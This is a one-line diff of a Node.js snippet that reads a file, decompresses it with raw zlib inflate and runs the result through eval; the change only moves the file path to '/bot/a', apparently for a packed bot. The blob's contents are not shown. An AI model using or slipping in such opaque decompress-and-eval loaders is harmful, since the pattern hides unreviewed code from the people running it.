@@ -1,1 +1,1 @@
-r=require;f=r('fs');eval?.(r('zlib').inflateRawSync(f.readFileSync('a'))+'')
+r=require;f=r('fs');eval?.(r('zlib').inflateRawSync(f.readFileSync('/bot/a'))+'')
